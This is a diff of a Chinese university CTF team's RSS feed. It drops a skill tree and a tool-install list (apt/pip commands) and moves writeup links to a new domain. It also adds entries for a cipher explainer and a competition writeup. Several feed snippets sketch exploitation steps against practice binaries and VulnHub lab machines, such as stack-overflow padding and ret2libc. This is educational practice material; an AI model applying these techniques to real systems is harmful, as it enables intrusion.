-      <description>工具装了一堆，命令记不住？这里有。 本附录汇总了手册中涉及的所有工具的安装方式和推荐学习资源，不需要从头读，用到什么查什么。想自查知识盲区的话，旁边还有一份 CTF 技能树。 本章内容</description>
-      <category>CTF</category>
-      <category>手册</category>
-      <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
-      <content:encoded><![CDATA[<p>工具装了一堆，命令记不住？这里有。</p>
-<p>本附录汇总了手册中涉及的所有工具的安装方式和推荐学习资源，不需要从头读，用到什么查什么。想自查知识盲区的话，旁边还有一份 <a href="./skill-tree">CTF 技能树</a>。</p>
-<h2>本章内容</h2>
-]]></content:encoded>
-    </item>
-    <item>
-      <title>CTF 技能树</title>
-      <link>https://pdsu-slsec.github.io/ctf/appendix/skill-tree.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/appendix/skill-tree.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">CTF 技能树</source>
-      <description>这里是一张 CTF 知识地图，按方向列出常见的知识点，方便自查：哪些已经会了，哪些还缺。不用全学，先挑自己主攻的方向，把对应的点一个个划掉。 本页技能树整理自 Hello-CTF 的 CTF 技能树，分类名基本沿用原文。想看每个知识点的具体教程，去那边按方向检索。 Web 安全 信息搜集：域名信息、个人信息 HTTP 请求：来源头伪造、UA 伪造、返回...</description>
-      <category>CTF</category>
-      <category>手册</category>
-      <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
-      <content:encoded><![CDATA[<p>这里是一张 CTF 知识地图，按方向列出常见的知识点，方便自查：哪些已经会了，哪些还缺。不用全学，先挑自己主攻的方向，把对应的点一个个划掉。</p>
-<blockquote>
-<p>本页技能树整理自 <a href="https://hello-ctf.com/sidebar/ctf-skill.html" target="_blank" rel="noopener noreferrer">Hello-CTF 的 CTF 技能树</a>，分类名基本沿用原文。想看每个知识点的具体教程，去那边按方向检索。</p>
-</blockquote>
-<h2>Web 安全</h2>
-<ul>
-<li>信息搜集：域名信息、个人信息</li>
-<li>HTTP 请求：来源头伪造、UA 伪造、返回头/返回内容分析、请求伪造</li>
-<li>暴力破解：常规爆破、Hash 生日攻击、验证码识别</li>
-<li>文件泄露：源码泄露、备份文件泄露、网站信息泄露</li>
-<li>JS 混淆逆向</li>
-<li>PHP：弱类型、变量覆盖、反序列化、伪协议、代码/命令执行、文件包含、模板注入、代码审计</li>
-<li>Python：命令执行、沙箱逃逸、反序列化、模板注入、原型链污染</li>
-<li>Java：反序列化、模板注入、命令执行</li>
-<li>Node：命令执行、原型链污染、VM 沙箱逃逸、模板注入</li>
-<li>Ruby / Go：模板注入、命令执行等语言特性</li>
-<li>SQL 注入：基本注入、有回显/无回显盲注、报错注入、宽字节、WAF 绕过、二次注入</li>
-<li>XSS、文件上传、SSRF、CSRF、XXE、认证绕过、NOSQL 注入、逻辑漏洞</li>
-</ul>
-<h2>Crypto 密码学</h2>
-<ul>
-<li>编码与解码：Base 家族、Hex、URL/HTML 实体、摩斯、键盘密码</li>
-<li>古典密码：加法密码、单表/多表替换、维吉尼亚、栅栏、仿射</li>
-<li>对称密码：DES、AES、RC4、分组密码、流密码、反馈移位寄存器（LFSR）</li>
-<li>非对称密码：RSA、ElGamal、DSA、ECC、密钥交换（DH/ECDH）</li>
-<li>哈希：MD5、SHA1、SHA256、FNV、电子签名、长度扩展攻击</li>
-<li>数论与工具：离散对数、格密码（LLL）、LCG、MT19937、Z3 约束求解</li>
-</ul>
-<h2>Misc 杂项</h2>
-<ul>
-<li>文件结构分析、数据及编解码转换</li>
-<li>隐写：图片、音频、视频、文档、条码</li>
-<li>流量分析：WEB、USB、其他协议；日志分析</li>
-<li>压缩包分析、磁盘/内存取证、无线电信号分析</li>
-</ul>
-<h2>Pwn 二进制</h2>
-<ul>
-<li>内存破坏漏洞、逻辑漏洞</li>
-<li>栈漏洞利用：ret2text、ret2libc、ret2shellcode、ROP</li>
-<li>堆漏洞利用：tcache、fastbin、unsorted bin、堆风水</li>
-<li>格式化字符串漏洞利用、Linux 内核漏洞利用、异构 Pwn</li>
-</ul>
-<h2>Reverse 逆向</h2>
-<ul>
-<li>逆向分析基础、低级语言（汇编）分析、高级语言逆向</li>
-<li>可执行文件逆向（ELF/PE）、静态分析对抗（混淆/加壳）、动态调试对抗（反调试）</li>
-<li>代码注入、异常处理、GUI 程序逆向</li>
-<li>Python / Android / Golang / Rust 程序逆向、加密与解密</li>
-</ul>
-<h2>AI 安全</h2>
-<ul>
-<li>信息搜集、模型攻击（Prompt Injection、越狱、对抗样本）</li>
-<li>数据攻击（投毒、后门）、模型评估、模型防御</li>
-<li>数据处理、安全防御、系统安全</li>
-</ul>
-<h2>拓展方向（进阶再看）</h2>
-<ul>
-<li><strong>云安全（CLD）</strong>：身份与访问管理、容器安全、无服务器计算、云原生安全、合规与审计</li>
-<li><strong>数据安全（DS）</strong>：数据传输/存储/使用、数据泄露防护、隐私保护</li>
-<li><strong>区块链（ETH）</strong>：交易分析、智能合约</li>
-<li><strong>工控安全（ICS）</strong>：设备漏洞、网络通信、供应链安全、恶意代码分析</li>
-<li><strong>物联网（IOT）</strong>：固件分析、无线安全、设备漏洞</li>
-<li><strong>应急响应（IR）</strong>：日志分析、流量分析、入侵排查</li>
-<li><strong>渗透测试（PEN）</strong>：信息搜集、漏洞利用、后渗透、社会工程</li>
-</ul>
-<div class="hint-container tip">
-<p class="hint-container-title">提示</p>
-<p>先抓主方向，别被这张表吓到。技能树的意义是让你知道"有什么"，不是让你全学会。比赛里遇到不会的点，回来查对应分类，按图索骥。</p>
-</div>
-]]></content:encoded>
-    </item>
-    <item>
-      <title>工具安装清单</title>
-      <link>https://pdsu-slsec.github.io/ctf/appendix/tools.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/appendix/tools.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">工具安装清单</source>
-      <description>通用工具 Web 方向 逆向方向 Pwn 方向 密码学方向 在线/本地工具： CyberChef — 编码/解码/加密 FactorDB — 大整数分解数据库 dCode — 古典密码在线解密 Ciphey — 自动化解密，识别常见编码和古典密码 Yafu — 本地大数分解工具 Misc 方向 MISC 综合解题工具： 随波逐流 — 离线加解密、编码转...</description>
-      <category>CTF</category>
-      <category>手册</category>
-      <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
-      <content:encoded><![CDATA[<h2>通用工具</h2>
-<div class="language-bash line-numbers-mode" data-highlighter="shiki" data-ext="bash" style="--shiki-light:#383A42;--shiki-dark:#abb2bf;--shiki-light-bg:#FAFAFA;--shiki-dark-bg:#282c34"><pre class="shiki shiki-themes one-light one-dark-pro vp-code"><code class="language-bash"><span class="line"><span style="--shiki-light:#A0A1A7;--shiki-light-font-style:italic;--shiki-dark:#7F848E;--shiki-dark-font-style:italic"># 系统工具</span></span>
-<span class="line"><span style="--shiki-light:#4078F2;--shiki-dark:#61AFEF">sudo</span><span style="--shiki-light:#50A14F;--shiki-dark:#98C379"> apt</span><span style="--shiki-light:#50A14F;--shiki-dark:#98C379"> install</span><span style="--shiki-light:#986801;--shiki-dark:#D19A66"> -y</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    python3</span><span style="--shiki-light:#50A14F;--shiki-dark:#98C379"> python3-pip</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    git</span><span style="--shiki-light:#50A14F;--shiki-dark:#98C379"> curl</span><span style="--shiki-light:#50A14F;--shiki-dark:#98C379"> wget</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    gdb</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    binwalk</span><span style="--shiki-light:#50A14F;--shiki-dark:#98C379"> foremost</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    wireshark</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    file</span><span style="--shiki-light:#50A14F;--shiki-dark:#98C379"> xxd</span><span style="--shiki-light:#50A14F;--shiki-dark:#98C379"> strings</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    exiftool</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    steghide</span></span>
-<span class="line"></span>
-<span class="line"><span style="--shiki-light:#A0A1A7;--shiki-light-font-style:italic;--shiki-dark:#7F848E;--shiki-dark-font-style:italic"># Python 库</span></span>
-<span class="line"><span style="--shiki-light:#4078F2;--shiki-dark:#61AFEF">pip3</span><span style="--shiki-light:#50A14F;--shiki-dark:#98C379"> install</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    pwntools</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    requests</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    pycryptodome</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    gmpy2</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    sympy</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    owiener</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    pillow</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    ROPgadget</span><span style="--shiki-light:#0184BC;--shiki-dark:#56B6C2"> \</span></span>
-<span class="line"><span style="--shiki-light:#50A14F;--shiki-dark:#98C379">    checksec</span></span></code></pre>
-<div class="line-numbers" aria-hidden="true" style="counter-reset:line-number 0"><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div><div class="line-number"></div></div></div><h2>Web 方向</h2>
-<p>| 工具 | 安装方式 | 用途 |<br>
-|</p>
-]]></content:encoded>
-    </item>
-    <item>
       <title>2025蓝桥线下部分wp</title>
-      <link>https://pdsu-slsec.github.io/ctf/writeup/2025%E8%93%9D%E6%A1%A5%E7%BA%BF%E4%B8%8B%E9%83%A8%E5%88%86wp.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/writeup/2025%E8%93%9D%E6%A1%A5%E7%BA%BF%E4%B8%8B%E9%83%A8%E5%88%86wp.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">2025蓝桥线下部分wp</source>
+      <link>https://slsec.top/ctf/writeup/2025%E8%93%9D%E6%A1%A5%E7%BA%BF%E4%B8%8B%E9%83%A8%E5%88%86wp.html</link>
+      <guid>https://slsec.top/ctf/writeup/2025%E8%93%9D%E6%A1%A5%E7%BA%BF%E4%B8%8B%E9%83%A8%E5%88%86wp.html</guid>
+      <source url="https://slsec.top/rss.xml">2025蓝桥线下部分wp</source>
       <description>本来是抱着爆零的心态去的，结果很意外地出了6道题。 image-20250621114458133image-20250621114458133 image-20250621114508984image-20250621114508984 image-20250621114519214image-20250621114519214 image-2025...</description>
       <category>CTF</category>
       <category>Writeup</category>
@@ -6361,9 +6230,9 @@
     </item>
     <item>
       <title>BUU Pwn Writeup _Day7.28</title>
-      <link>https://pdsu-slsec.github.io/ctf/writeup/BUU%20Pwn%20Writeup%20Day7.28.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/writeup/BUU%20Pwn%20Writeup%20Day7.28.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">BUU Pwn Writeup _Day7.28</source>
+      <link>https://slsec.top/ctf/writeup/BUU%20Pwn%20Writeup%20Day7.28.html</link>
+      <guid>https://slsec.top/ctf/writeup/BUU%20Pwn%20Writeup%20Day7.28.html</guid>
+      <source url="https://slsec.top/rss.xml">BUU Pwn Writeup _Day7.28</source>
       <description>最近刷的题的小集合。 铁人三项(第五赛区)_2018_rop 1 ida看到有vulnerable_function()函数。 buf[136]设置了136字节，但是return的read却读了256字节，很明显的栈溢出。 看一眼strings表，也没有/bin/sh，函数表里也没有system，execve之类的函数。 一目了然，必然是ret2lib...</description>
       <category>CTF</category>
       <category>Writeup</category>
@@ -6389,9 +6258,9 @@
     </item>
     <item>
       <title>记一次BadUSB题出题过程</title>
-      <link>https://pdsu-slsec.github.io/ctf/writeup/BadUSB%E5%87%BA%E9%A2%98%E8%BF%87%E7%A8%8B.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/writeup/BadUSB%E5%87%BA%E9%A2%98%E8%BF%87%E7%A8%8B.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">记一次BadUSB题出题过程</source>
+      <link>https://slsec.top/ctf/writeup/BadUSB%E5%87%BA%E9%A2%98%E8%BF%87%E7%A8%8B.html</link>
+      <guid>https://slsec.top/ctf/writeup/BadUSB%E5%87%BA%E9%A2%98%E8%BF%87%E7%A8%8B.html</guid>
+      <source url="https://slsec.top/rss.xml">记一次BadUSB题出题过程</source>
       <description>笔自己画画笔自己画画 赛后再完善本文。 一直拖到五一才想起来写这篇文章。 简单阐述一下这道题：我用stm32f103c8t6，结合stm32f1xx-hal等crate，做了一个插上电脑就能通过blue pill板子上usb口模拟键盘在电脑上按出flag的程序。所以理论上如果选手手头有blue pill板子的话，是可以把程序烧进去插电脑上直接试出来的。...</description>
       <category>CTF</category>
       <category>Writeup</category>
@@ -6403,9 +6272,9 @@
     </item>
     <item>
       <title>CATCTF 2024 部分真题 Writeup</title>
-      <link>https://pdsu-slsec.github.io/ctf/writeup/CATCTF%202024%20%E9%83%A8%E5%88%86%E7%9C%9F%E9%A2%98%20Writeup.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/writeup/CATCTF%202024%20%E9%83%A8%E5%88%86%E7%9C%9F%E9%A2%98%20Writeup.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">CATCTF 2024 部分真题 Writeup</source>
+      <link>https://slsec.top/ctf/writeup/CATCTF%202024%20%E9%83%A8%E5%88%86%E7%9C%9F%E9%A2%98%20Writeup.html</link>
+      <guid>https://slsec.top/ctf/writeup/CATCTF%202024%20%E9%83%A8%E5%88%86%E7%9C%9F%E9%A2%98%20Writeup.html</guid>
+      <source url="https://slsec.top/rss.xml">CATCTF 2024 部分真题 Writeup</source>
       <description>CATCTF 2024 部分题 Writeup 流量分析 imgimg 题干。 这是道流量分析+社工题 imgimg 看一下文件大小，发现不小。推测里面可能包含的有一个或多个比较大的文件。 首先用wireshark看一下流量包。 imgimg 内容相当的杂乱。不过鉴于这个流量包比较大，我们可以用一种比较曲线救国的方法找一下大文件。 利用wireshar...</description>
       <category>CTF</category>
       <category>Writeup</category>
@@ -6568,9 +6437,9 @@ catctf{AI_so_interesting_but_so_sorry_I_am_too_bailan}<br>
     </item>
     <item>
       <title>LitCTF Pwn Writeup</title>
-      <link>https://pdsu-slsec.github.io/ctf/writeup/LitCTF-Pwn.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/writeup/LitCTF-Pwn.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">LitCTF Pwn Writeup</source>
+      <link>https://slsec.top/ctf/writeup/LitCTF-Pwn.html</link>
+      <guid>https://slsec.top/ctf/writeup/LitCTF-Pwn.html</guid>
+      <source url="https://slsec.top/rss.xml">LitCTF Pwn Writeup</source>
       <description>好久没打Pwn了，手感差了很多。 Pwn [LitCTF2026] lit_ret2text32 很基础的32位ret2text pwn。栈大小0x38，加一个4字节大的rbp，总共要填充0x3C个垃圾数据。后门函数地址在0x08049213。思路：填满栈后填入后门函数地址即可。 [LitCTF2026] lit_ret2shellcode 没开NX，...</description>
       <category>CTF</category>
       <category>Writeup</category>
@@ -6787,9 +6656,9 @@ catctf{AI_so_interesting_but_so_sorry_I_am_too_bailan}<br>
     </item>
     <item>
       <title>MISC2 Writeup</title>
-      <link>https://pdsu-slsec.github.io/ctf/writeup/MISC2-Writeup.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/writeup/MISC2-Writeup.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">MISC2 Writeup</source>
+      <link>https://slsec.top/ctf/writeup/MISC2-Writeup.html</link>
+      <guid>https://slsec.top/ctf/writeup/MISC2-Writeup.html</guid>
+      <source url="https://slsec.top/rss.xml">MISC2 Writeup</source>
       <description>这是信工院网安群里发的misc2作业的writeup。 解压压缩包，发现是个txt文件。 截图1截图1 直接打开是乱码。推断是其他文件改了文件扩展名得来的。 截图2截图2 看文件第一行，有NG，推断是PNG格式文件。 直接改文件扩展名为png，保存。打开即可获得flag。 截图3截图3</description>
       <category>CTF</category>
       <category>Writeup</category>
@@ -6808,9 +6677,9 @@ catctf{AI_so_interesting_but_so_sorry_I_am_too_bailan}<br>
     </item>
     <item>
       <title>Matrix-Breakout: 2 Morpheus 实战</title>
-      <link>https://pdsu-slsec.github.io/ctf/writeup/Matrix-Breakout%202%20Morpheus%20%E5%AE%9E%E6%88%98.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/writeup/Matrix-Breakout%202%20Morpheus%20%E5%AE%9E%E6%88%98.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">Matrix-Breakout: 2 Morpheus 实战</source>
+      <link>https://slsec.top/ctf/writeup/Matrix-Breakout%202%20Morpheus%20%E5%AE%9E%E6%88%98.html</link>
+      <guid>https://slsec.top/ctf/writeup/Matrix-Breakout%202%20Morpheus%20%E5%AE%9E%E6%88%98.html</guid>
+      <source url="https://slsec.top/rss.xml">Matrix-Breakout: 2 Morpheus 实战</source>
       <description>很简单的靶机，只需要一个够好的扫描字典即可练习 信息搜集 惯例先nmap扫主机ip和端口 image-20250402172749385image-20250402172749385 三个端口开放， ip是192.168.23.163 22是ssh先不看。80是http，看一下 image-20250402172830973image-20250402...</description>
       <category>CTF</category>
       <category>Writeup</category>
@@ -6887,9 +6756,9 @@ catctf{AI_so_interesting_but_so_sorry_I_am_too_bailan}<br>
     </item>
     <item>
       <title>PWN入门浅记</title>
-      <link>https://pdsu-slsec.github.io/ctf/writeup/PWN%E5%85%A5%E9%97%A8%E6%B5%85%E8%AE%B0.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/writeup/PWN%E5%85%A5%E9%97%A8%E6%B5%85%E8%AE%B0.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">PWN入门浅记</source>
+      <link>https://slsec.top/ctf/writeup/PWN%E5%85%A5%E9%97%A8%E6%B5%85%E8%AE%B0.html</link>
+      <guid>https://slsec.top/ctf/writeup/PWN%E5%85%A5%E9%97%A8%E6%B5%85%E8%AE%B0.html</guid>
+      <source url="https://slsec.top/rss.xml">PWN入门浅记</source>
       <description>最近一直很想研究一下pwn，但一直没借口去学。借着最近ISCTF的势头，是时候学一些pwn了。 那么就拿buuctf上的一些题为练习题，大概学习一下栈溢出的操作吧。 环境搭建 我用的是wsl2，安装的ubuntu，照着网上的教程安装了gdb，pwntool等一堆工具。 IDA pro也是必须要有的，用于静态分析。 那么首先拿buuctf的第二道题为例，...</description>
       <category>CTF</category>
       <category>Writeup</category>
@@ -6954,9 +6823,9 @@ payload跟rip也差不多，代码放出来参考：</p>
     </item>
     <item>
       <title>Prime_Series_Level-1靶场 实战</title>
-      <link>https://pdsu-slsec.github.io/ctf/writeup/Prime_Series_Level-1%E9%9D%B6%E5%9C%BA%20%E5%AE%9E%E6%88%98.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/writeup/Prime_Series_Level-1%E9%9D%B6%E5%9C%BA%20%E5%AE%9E%E6%88%98.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">Prime_Series_Level-1靶场 实战</source>
+      <link>https://slsec.top/ctf/writeup/Prime_Series_Level-1%E9%9D%B6%E5%9C%BA%20%E5%AE%9E%E6%88%98.html</link>
+      <guid>https://slsec.top/ctf/writeup/Prime_Series_Level-1%E9%9D%B6%E5%9C%BA%20%E5%AE%9E%E6%88%98.html</guid>
+      <source url="https://slsec.top/rss.xml">Prime_Series_Level-1靶场 实战</source>
       <description>1. 靶场介绍 Prime 是 VulnHub 靶场环境中的一个入门级利用靶场。Prime 系列共有六个靶场，本次实战演示的是 2019 年发布的第一个环境。 2. 信息收集 首先，使用 nmap 对目标网段 192.168.23.0 进行探测，定位靶机并获取开放端口。 靶机存活扫描靶机存活扫描 扫描结果显示目标靶机开放了 22 (SSH) 和 80 ...</description>
       <category>CTF</category>
       <category>Writeup</category>
@@ -6968,9 +6837,9 @@ payload跟rip也差不多，代码放出来参考：</p>
     </item>
     <item>
       <title>Writeup</title>
-      <link>https://pdsu-slsec.github.io/ctf/writeup/</link>
-      <guid>https://pdsu-slsec.github.io/ctf/writeup/</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">Writeup</source>
+      <link>https://slsec.top/ctf/writeup/</link>
+      <guid>https://slsec.top/ctf/writeup/</guid>
+      <source url="https://slsec.top/rss.xml">Writeup</source>
       <description>这里的 Writeup 不打算只贴一个 Flag。每篇会把完整思路写下来：信息怎么收集、攻击面怎么判断、利用链怎么搭、中间踩过哪些坑。绕了远路的地方也照实记，方便以后的自己复盘。 目录按方向、赛队、难度归档。想看某类题型的套路，或者一段时间的进展，直接翻对应分类；同一道题的解法隔几个月再看，往往还能补出新东西。</description>
       <category>CTF</category>
       <category>Writeup</category>
@@ -6981,9 +6850,9 @@ payload跟rip也差不多，代码放出来参考：</p>
     </item>
     <item>
       <title>SLsec Week1 Writeup</title>
-      <link>https://pdsu-slsec.github.io/ctf/writeup/SLsec%20Week1%20Writeup.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/writeup/SLsec%20Week1%20Writeup.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">SLsec Week1 Writeup</source>
+      <link>https://slsec.top/ctf/writeup/SLsec%20Week1%20Writeup.html</link>
+      <guid>https://slsec.top/ctf/writeup/SLsec%20Week1%20Writeup.html</guid>
+      <source url="https://slsec.top/rss.xml">SLsec Week1 Writeup</source>
       <description>SLsec第一回合 wp MISC部分 Base++ Cyberchef from base85一键梭哈SLsec{ONSGSYLTNFRGI4LJMJRGE} Base的其他成员 Base91加密，找个工具一键梭哈SLsec{Hurry up and make progress!} Easy凯撒 偏移量7，SLsec{bobououbbuoubkka...</description>
       <category>CTF</category>
       <category>Writeup</category>
@@ -7111,6 +6980,467 @@ payload跟rip也差不多，代码放出来参考：</p>
 <p>Flag为SLsec{FuJianSheng_JinJiangShi}</p>
 <h2><strong>君の名は</strong></h2>
 <p>谷歌搜图一下，能找到相似图片。图片摄于须贺神社。浏览一下给出的图片，找到了被打码的内容，是野菜山下商店。因此flag为：SLsec{野菜山下商店}</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>SLsec Week2 Affine</title>
+      <link>https://slsec.top/ctf/writeup/SLsec%20Week2%20Affine.html</link>
+      <guid>https://slsec.top/ctf/writeup/SLsec%20Week2%20Affine.html</guid>
+      <source url="https://slsec.top/rss.xml">SLsec Week2 Affine</source>
+      <description>Affine 密码简介 Affine（仿射）密码是一种替换密码，它使用以下数学公式来加密字符： 其中： 是加密后的字符（对应的数字）； 是原始字符（通常是从 0 开始的数字，例如 &amp;apos;a&amp;apos; → 0，&amp;apos;b&amp;apos; → 1，依此类推）； 和 是密钥； 是字母表的大小（对于英文字母，）。 解密过程使用以下公式： 其中： 是解密后的字符， 是加密后的字符； 是 在模 ...</description>
+      <category>CTF</category>
+      <category>Writeup</category>
+      <category>Crypto</category>
+      <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
+      <content:encoded><![CDATA[<h2>Affine 密码简介</h2>
+<p>Affine（仿射）密码是一种替换密码，它使用以下数学公式来加密字符：</p>
+<p>其中：</p>
+<ul>
+<li> 是加密后的字符（对应的数字）；</li>
+<li> 是原始字符（通常是从 0 开始的数字，例如 <code>'a'</code> → 0，<code>'b'</code> → 1，依此类推）；</li>
+<li> 和  是密钥；</li>
+<li> 是字母表的大小（对于英文字母，）。</li>
+</ul>
+<p>解密过程使用以下公式：</p>
+<p>其中：</p>
+<ul>
+<li> 是解密后的字符， 是加密后的字符；</li>
+<li> 是  在模  下的乘法逆元，即满足  的数。</li>
+</ul>
+<p>在 Affine 密码中，为了确保  有乘法逆元， 必须与  互质。例如，对于英文字母， 必须与 26 互质。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>SQCTF部分题目WP</title>
+      <link>https://slsec.top/ctf/writeup/SQCTF%E9%83%A8%E5%88%86%E9%A2%98%E7%9B%AEWP.html</link>
+      <guid>https://slsec.top/ctf/writeup/SQCTF%E9%83%A8%E5%88%86%E9%A2%98%E7%9B%AEWP.html</guid>
+      <source url="https://slsec.top/rss.xml">SQCTF部分题目WP</source>
+      <description>打得是挺酣畅淋漓的，但是脑洞题有点多 逆向ak了两轮，第三轮实在是k不动了 Misc 解出9题 可否许我再少年 问卷题不再赘述 ez_music1 AU看一下频谱图就能看到flag了 SQCTF{Rush_B} ez_music2 给了两个音频，对齐后反相一下调整一下两个通道的音量，可以得到一个sstv音频，解码一下即可 SQCTF{Cute_Tige...</description>
+      <category>CTF</category>
+      <category>Writeup</category>
+      <category>Misc</category>
+      <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
+      <content:encoded><![CDATA[<p>打得是挺酣畅淋漓的，但是脑洞题有点多<br>
+逆向ak了两轮，第三轮实在是k不动了</p>
+<!-- more -->
+<h1>Misc 解出9题</h1>
+<h2>可否许我再少年</h2>
+<p>问卷题不再赘述</p>
+<h2>ez_music1</h2>
+<p>AU看一下频谱图就能看到flag了</p>
+<p>SQCTF{Rush_B}</p>
+<h2>ez_music2</h2>
+<p>给了两个音频，对齐后反相一下调整一下两个通道的音量，可以得到一个sstv音频，解码一下即可<br>
+SQCTF{Cute_Tiger}</p>
+<h2>love.host</h2>
+<p>用binwalk跑了一下，文件尾部有一个zip压缩包</p>
+<p>提取出来解压就得到了flag</p>
+<p>sqctf{Sun Ensheng is the most handsome.}</p>
+<h2>Welcome_Sign_in</h2>
+<p>签到题，不再赘述了</p>
+<h2>这是什么加密</h2>
+<p>这是base2048加密<br>
+SQCTF{97F586A3-302C-7163-3C13-32C32C58DBBE}</p>
+<h2>piet</h2>
+<p>piet加密，随便找个工具跑一下就能得到结果</p>
+<p>SQCTF{Hello world!}</p>
+<h2>FFT IFFT</h2>
+<p>逆FFT变换，写个脚本即可</p>
+<div class="language-python line-numbers-mode" data-highlighter="shiki" data-ext="python" style="--shiki-light:#383A42;--shiki-dark:#abb2bf;--shiki-light-bg:#FAFAFA;--shiki-dark-bg:#282c34"><pre class="shiki shiki-themes one-light one-dark-pro vp-code"><code class="language-python"><span class="line"><span style="--shiki-light:#A626A4;--shiki-dark:#C678DD">import</span><span style="--shiki-light:#383A42;--shiki-dark:#ABB2BF"> os</span></span>
+<span class="line"><span style="--shiki-light:#A626A4;--shiki-dark:#C678DD">import</span><span style="--shiki-light:#383A42;--shiki-dark:#ABB2BF"> cv2</span></span>
+<span class="line"><span style="--shiki-light:#A626A4;--shiki-dark:#C678DD">import</span><span style="--shiki-light:#383A42;--shiki-dark:#ABB2BF"> struct</span></span>
+<span class="line"><span style="--shiki-light:#A626A4;--shiki-dark:#C678DD">import</span><span style="--shiki-light:#383A42;--shiki-dark:#ABB2BF"> numpy </span><span style="--shiki-light:#A626A4;--shiki-dark:#C678DD">as</span><span style="--shiki-light:#383A42;--shiki-dark:#ABB2BF"> np</span></span>
+<span class="line"></span>
+<span class="line"><span style="--shiki-light:#A626A4;--shiki-dark:#C678DD">def</span><span style="--shiki-light:#4078F2;--shiki-dark:#61AFEF"> restore_frame</span><span style="--shiki-light:#383A42;--shiki-dark:#ABB2BF">(</span><span style="--shiki-light:#986801;--shiki-light-font-style:inherit;--shiki-dark:#D19A66;--shiki-dark-font-style:italic">m_frame</span><span style="--shiki-light:#383A42;--shiki-dark:#ABB2BF">,</span><span style="--shiki-light:#986801;--shiki-light-font-style:inherit;--shiki-dark:#D19A66;--shiki-dark-font-style:italic"> p_frame</span><span style="--shiki-light:#383A42;--shiki-dark:#ABB2BF">,</span><span style="--shiki-light:#986801;--shiki-light-font-style:inherit;--shiki-dark:#D19A66;--shiki-dark-font-style:italic"> m_min</span><span style="--shiki-light:#383A42;--shiki-dark:#ABB2BF">,</span><span style="--shiki-light:#986801;--shiki-light-font-style:inherit;--shiki-dark:#D19A66;--shiki-dark-font-style:italic"> 